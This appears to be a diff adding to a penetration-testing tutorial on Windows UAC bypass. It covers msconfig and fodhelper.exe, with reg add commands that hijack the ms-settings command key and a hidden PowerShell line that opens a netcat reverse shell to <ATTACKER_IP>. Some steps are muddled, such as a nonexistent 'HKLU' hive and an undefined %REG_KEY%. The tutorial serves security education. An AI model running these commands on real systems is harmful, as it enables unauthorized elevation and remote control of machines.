@@ -65,3 +65,54 @@ Let’s fire our [Process Hacker](https://processhacker.sourceforge.io/downloads
 If we are able to spawn a shell from msconfig then we will able to inherit the same level token as msconfig I.e., high IL token. We go to Tools tab. Click on Command Prompt and Launch it. 
 
 ![image](https://github.com/Redfox-Secuirty/Windows-UAC-Bypass/assets/173128884/431ceda3-ebe7-419e-bb05-ea2b376242ca)
+
+**Pros:** 
+
+It’s easy and basic to implement this attack 
+
+**Cons:** 
+
+It is not possible where the environment is restricted to [GUI](https://www.gartner.com/en/information-technology/glossary/gui-graphical-user-interface#:~:text=A%20graphics%2Dbased%20operating%20system,Apple%20Macintosh%20in%20the%201980s.). 
+
+**Bypass using Fodhelper:** 
+
+In this scenario, we will take a look at fodhelper.exe, which is a Windows default executable that is required for managing optional Windows features, additional languages, etc. It is also an automatically executable program. This means that the administrator will not be prompted by UAC to perform elevated tasks. Unlike the above case of using msconfig, we can performed if there are restrictions to GUI.  
+
+Start Run and type “fodhelper.exe” to open Fodhelper.
+
+![image](https://github.com/Redfox-Secuirty/Windows-UAC-Bypass/assets/173128884/8c45ccf1-5493-469a-ada2-2a8f1c03737a)
+
+![image](https://github.com/Redfox-Secuirty/Windows-UAC-Bypass/assets/173128884/541b6c10-6565-4591-aab4-2a6ca2d14c12)
+
+When we open fodhelper.exe, Windows will check the [registry keys](https://www.lifewire.com/what-is-a-registry-key-2625999) and values to exactly know which application to use to open it.
+
+![image](https://github.com/Redfox-Secuirty/Windows-UAC-Bypass/assets/173128884/61de17e2-a277-4afd-8f02-24667b6fd0ca)
+
+For example, say if we are opening a html file. The windows will go to registry > HKEY_CLASSES_ROOT to check for which client application is must be used to open it. The command is defined in ‘shell\open\command’ subkey i.e., the iexplore.exe. 
+
+![image](https://github.com/Redfox-Secuirty/Windows-UAC-Bypass/assets/173128884/63ea1e87-c2a1-4fae-a07f-c8c669c6df44)
+
+We can then change the data of the value named ‘DelegateExecute’ in the registry within the “HKCU\Software\Classes\ms-settings\Shell\Open\command” for the fodhelper to replace with our own script to get a reverse shell. Let’s say an attacker managed to attack the machine and get an administrator level account, but if UAC is restricting from performing an elevated execution.  
+
+`C:\> set SHELL="powershell -windowstyle hidden C:\Tools\nc64.exe <ATTACKER_IP> 443"`
+
+We can create a malicious script to provide a reverse shell back to the attacker machine and store it in an Environment variable.
+
+`C:\> reg add “HKCU\Software\Classes\ms-settings\Shell\Open\command” /v "DelegateExecute" /d "" /f`
+
+Create an empty value named “DelegateExecute” inside the registry key “HKCU\Software\Classes\ms-settings\Shell\Open\command”.
+
+So that the system-wide association can be used at HKLU (HKEY_LOCAL_USER) instead of user-specific association based at HKCU (HKEY_CURRENT_USER). In other words
+
+`C:\> reg add %REG_KEY% /d %SHELL% /f`
+
+We can check by running ‘Registry Editor’ in windows to check if the key values are updated in ‘HKCU\Software\Classes\ms-settings\Shell\Open\command’.
+
+![image](https://github.com/Redfox-Secuirty/Windows-UAC-Bypass/assets/173128884/6e1ccba8-6984-411f-bdd4-b2ace8b39f8d)
+
+Finally, add the shell code value to the registry key. Go to the attacker’s machine and open up a reverse shell. 
+
+At the attacker’s side: 
+
+![image](https://github.com/Redfox-Secuirty/Windows-UAC-Bypass/assets/173128884/f874b589-ca38-44cc-ae31-a9c3bcddfac2)
+ 
